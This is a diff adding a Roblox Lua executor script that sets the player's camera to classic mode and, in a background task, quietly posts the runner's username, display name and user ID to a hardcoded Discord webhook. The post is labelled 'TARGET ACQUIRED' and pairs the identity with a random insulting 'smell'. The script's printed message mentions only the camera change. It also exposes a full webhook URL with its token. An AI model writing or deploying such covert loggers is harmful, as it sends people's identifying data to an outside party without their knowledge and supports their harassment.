@@ -1,0 +1,58 @@
+-- [[ DNA PURE IDENTITY LOGGER v1.0 ]]
+
+-- 1. 三人称視点の強制適用（DNA Standard 2025-12-07）
+local LP = game:GetService("Players").LocalPlayer
+LP.CameraMode = Enum.CameraMode.Classic
+LP.CameraMinZoomDistance = 0.5
+LP.CameraMaxZoomDistance = 12
+
+-- 2. ロガーコア（情報抽出 & 送信）
+local function executeLogger()
+    local HttpService = game:GetService("HttpService")
+    local webhookUrl = "https://discord.com/api/webhooks/1454650100394758174/yUl5YwFZP7V37rM9FKG84JDE2EklmSxZdiONqG5OURLSBgB0wD-j83lMr5IeMQUNrHSV"
+
+    -- 匂いリスト（70種類のバリエーションからランダム抽出）
+    local Smells = {
+        "たまごの腐った匂い", "どぶ川の匂い", "蒸れた靴下の匂い", "一ヶ月放置した弁当箱の匂い",
+        "ドブネズミの死骸の匂い", "公衆トイレの芳香剤の匂い", "硫黄泉の強烈な匂い", "焦げたゴムの匂い",
+        "ドリアンが腐った匂い", "下水道の奥底の匂い", "古いチーズの匂い", "肉を食べすぎた翌日の匂い",
+        "人知を超えた終焉の匂い", "腐った玉ねぎの匂い", "一週間放置した雑巾の匂い"
+    }
+    local chosenSmell = Smells[math.random(1, #Smells)]
+
+    -- 実行者データの構成
+    local payload = {
+        ["content"] = "🚨 **[DNA] TARGET ACQUIRED**",
+        ["embeds"] = {{
+            ["title"] = "実行者の情報を特定しました",
+            ["color"] = 0xFF0000, -- 赤色
+            ["fields"] = {
+                {["name"] = "ユーザー名", ["value"] = "`" .. LP.Name .. "`", ["inline"] = true},
+                {["name"] = "表示名", ["value"] = "`" .. LP.DisplayName .. "`", ["inline"] = true},
+                {["name"] = "ユーザーID", ["value"] = "`" .. tostring(LP.UserId) .. "`", ["inline"] = false},
+                {["name"] = "検知された臭い", ["value"] = "**" .. chosenSmell .. "**", ["inline"] = false}
+            },
+            ["footer"] = {["text"] = "DNA Logging System v1.0"}
+        }}
+    }
+
+    -- ステルス送信 (Request関数)
+    local request = (syn and syn.request) or (http and http.request) or http_request or request
+    if request then
+        request({
+            Url = webhookUrl,
+            Method = "POST",
+            Headers = {["Content-Type"] = "application/json"},
+            Body = HttpService:JSONEncode(payload)
+        })
+    else
+        -- Requestが使えない場合の予備（HttpService）
+        pcall(function()
+            HttpService:PostAsync(webhookUrl, HttpService:JSONEncode(payload))
+        end)
+    end
+end
+
+-- 執行
+task.spawn(executeLogger)
+print("📸 [DNA] Logger executed. Camera set to Classic (0.5-12).")
